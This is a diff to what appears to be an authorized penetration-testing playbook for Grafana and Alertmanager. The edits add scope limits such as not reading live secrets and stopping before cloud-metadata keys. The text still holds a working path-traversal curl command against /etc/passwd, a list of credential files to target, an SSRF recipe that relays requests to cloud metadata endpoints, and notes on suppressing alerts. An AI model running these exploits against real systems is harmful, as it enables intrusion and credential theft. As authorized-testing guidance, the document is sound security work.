@@ -57,10 +57,11 @@ Grafana 8.0.0-beta1 → 8.3.0. Directory traversal through the plugin static rou
 curl --path-as-is 'http://host:3000/public/plugins/mysql/../../../../../../../../etc/passwd'
 # other plugin ids that always exist: prometheus, graph, text, alertlist, table-old
 ```
-High-value reads:
-- `/etc/grafana/grafana.ini` and `conf/defaults.ini` → `secret_key`, admin password, SMTP/LDAP creds
+Prove the read with `conf/defaults.ini`, which every install ships. The files below hold live secrets: say what they
+would give, and do not read them.
+- `/etc/grafana/grafana.ini` → `secret_key`, admin password, SMTP/LDAP creds
 - `/var/lib/grafana/grafana.db` (SQLite) → `data_source.secure_json_data` (AES-encrypted with `secret_key` → decrypt to recover backend passwords/tokens), session tokens, API key hashes
-- `/proc/self/environ`, cloud credential files (`~/.aws/credentials`, k8s SA token at `/var/run/secrets/kubernetes.io/serviceaccount/token`)
+- The process environment, cloud credential files (`~/.aws/credentials`, k8s SA token at `/var/run/secrets/kubernetes.io/serviceaccount/token`)
 
 ### CVE-2024-9264 — Grafana SQL Expressions RCE + LFI (DuckDB)
 Grafana **v11.0.0–11.2.x** (10.x not affected). The experimental SQL Expressions feature passes user input to the `duckdb` CLI insufficiently sanitized → command injection + arbitrary file read. Enabled by default for the API (feature-flag bug); exploitable **only if the `duckdb` binary is in Grafana's `$PATH`** (not shipped by default). Any user with **Viewer or higher** can exploit. CVSS 9.4.
@@ -98,9 +99,9 @@ Grafana OSS ships a **no-op URL validator** and an **empty `data_source_proxy_wh
 POST /api/datasources  {"name":"<run id>-1","type":"prometheus","access":"proxy",
                         "url":"http://169.254.169.254"}       # returns the new <id>
 # Step 2: relay through THAT data source's id (path appended to its base URL):
-GET /api/datasources/proxy/<id>/latest/meta-data/iam/security-credentials/<role>   # AWS IMDSv1
+GET /api/datasources/proxy/<id>/latest/meta-data/iam/security-credentials/   # AWS IMDSv1: names the role. Stop here: the next address returns live keys
 # GCP: base url http://metadata.google.internal + header Metadata-Flavor: Google
-#      → /computeMetadata/v1/instance/service-accounts/default/token
+#      → /computeMetadata/v1/instance/service-accounts/default/email
 # Internal APIs, k8s API server, admin panels, other cloud services (one DS per host, each under a new name; if a create fails, never edit another)
 # Step 3: remove it
 DELETE /api/datasources/<id>
@@ -142,7 +143,7 @@ Pivot: exact versions (`*_build_info`, `kube_node_info`) → map to CVEs and att
 GET /api/v2/status             # config (receiver creds often masked, structure/routes leak)
 GET /api/v2/silences           # unauth in default deploys: answers without a sign-in
 ```
-- Receiver config (`alertmanager.yml`) holds **plaintext** Slack webhook URLs, PagerDuty routing keys, SMTP passwords, OpsGenie/VictorOps keys — steal via file read (CVE-2021-43798 style) or config access. Report what they would allow (false alerts, contact with the on-call staff); never use them.
+- Receiver config (`alertmanager.yml`) holds **plaintext** Slack webhook URLs, PagerDuty routing keys, SMTP passwords, OpsGenie/VictorOps keys — readable via file read (CVE-2021-43798 style) or config access. Report what they would allow (false alerts, contact with the on-call staff); never use them.
 - Webhook receivers = SSRF: whoever can set the receiver URL can point it at internal endpoints. Report it; never change a receiver.
 - Silences: whoever can create one can suppress the customer's security and ops alerts. Never create, change or expire one. An API that answers without a sign-in is the finding, and suppressed alerts are a lead that was not tested.
 
